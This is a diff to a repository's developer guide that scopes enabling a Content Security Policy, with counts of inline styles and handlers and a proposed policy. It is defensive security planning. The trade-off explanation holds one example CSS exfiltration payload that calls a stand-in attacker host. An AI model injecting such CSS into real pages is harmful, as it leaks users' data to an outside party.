@@ -96,6 +96,30 @@ Source of truth for working in this repo. Read before making structural changes.
   - Full backend suite (197/197) and `npm run lint` stayed clean throughout (regression insurance only, same caveat as Phase 1 — no automated test exercises frontend rendering in this project).
   - **This closes the entire XSS item down to CSP** — the only piece of the original Phase 1/2 scope still open.
 
+**CSP enablement — scoped 2026-09, not yet implemented.** `helmet`'s `contentSecurityPolicy: false` (`backend/server.js`) has been off since day one. Investigated the real surface area (same method as every prior scoping pass in this project — actual counts, not assumption) before deciding what a policy would need to allow:
+  - **170 inline `style="..."` attributes** across all 9 `frontend/components/*.js` files and `index.html` — the dominant blocker. A CSP `style-src` directive can only permit these via `'unsafe-inline'`; nonces and hashes don't apply to the `style=` attribute on arbitrary elements (only to `<style>`/`<script>` *elements*), so there is no clean way to allow 170 dynamically-generated, ever-changing attribute values short of `'unsafe-inline'` or refactoring every one of them to a CSS class — confirmed this is a real constraint of the CSP spec, not an oversight. Refactoring all 170 is a materially separate, large effort, not something to fold into "enable CSP" — flagged as its own future item, not silently skipped.
+  - **Exactly 1 inline event-handler attribute** in the entire codebase (`invoices.js`'s modal-close button: `onclick="document.getElementById('modal-overlay').style.display='none'"`) — every other event in this app is wired via `.addEventListener` after the `innerHTML` render, confirmed by grepping for `on[a-z]+="` across every component. This is the one thing standing between `script-src` needing `'unsafe-inline'` (which would defeat most of CSP's actual XSS protection) and not needing it at all — trivial fix, convert to `addEventListener`.
+  - **No `eval()`/`new Function()` usage anywhere** — `script-src` doesn't need `'unsafe-eval'`.
+  - **No inline `<script>` blocks** — only the one `<script type="module" src="./app.js">`, same-origin.
+  - **External resources**: Google Fonts' CSS (`fonts.googleapis.com`, referenced in both `index.html`'s `<link>` and `styles.css`'s `@import`) and font files (`fonts.gstatic.com`) — both need explicit allowlisting (`style-src`/`font-src` respectively). No external images, no `data:` URIs, no `javascript:` URLs found anywhere.
+  - **Both `<form>` elements** (`index.html`'s login/signup) have no `action` attribute — submission is handled entirely via JS `fetch`+`preventDefault()`, so `form-action` isn't a live concern beyond the default.
+  - **Related but separate complication, noted not fixed**: `app.js`'s `API_BASE` is hardcoded to `http://localhost:3001/api`. It happens to be same-origin with the page today (both served from `:3001`), so `connect-src 'self'` would work in the current dev setup, but this hardcoding is a pre-existing, unrelated fragility (would break outside local dev regardless of CSP) — flagged for awareness, explicitly not part of this scope.
+  - **Decided policy** (once the one inline handler is fixed):
+    ```
+    default-src 'self';
+    script-src 'self';
+    style-src 'self' 'unsafe-inline' https://fonts.googleapis.com;
+    font-src https://fonts.gstatic.com;
+    img-src 'self' data:;
+    connect-src 'self';
+    object-src 'none';
+    base-uri 'self';
+    form-action 'self';
+    ```
+    `style-src 'unsafe-inline'` is a deliberate, accepted trade-off, not an oversight — it leaves a narrower residual risk (CSS-only injection can't execute arbitrary JS in modern browsers, though CSS-exfiltration tricks like `background: url(attacker.com/?leaked-data)` remain theoretically possible) but is the only practical option without the 170-instance refactor, and is a common real-world compromise (locking down `script-src` tightly while leaving `style-src` looser, since script injection is the far more dangerous vector).
+  - **Implementation done bar**: fix the one inline `onclick`; enable the policy above in `helmet`; live-verify by loading every view (dashboard, customers, work orders, technicians, inventory, invoices, payments, reports, settings) plus every modal/form through Claude-in-Chrome, confirming zero CSP-violation console errors and that fonts/PDF links/all UI actions still work — not just that the server starts.
+  - **Explicitly out of scope even for a future implementation**: the 170-instance inline-style refactor (separate, large effort); fixing the hardcoded `API_BASE` (separate, unrelated issue); CSP violation-reporting infrastructure (`report-uri`/`report-to` — no error-tracking service exists in this project to receive reports).
+
 ## Development workflow / cost discipline
 
 - Do not rewrite working files. Inspect only what's relevant to the current task.
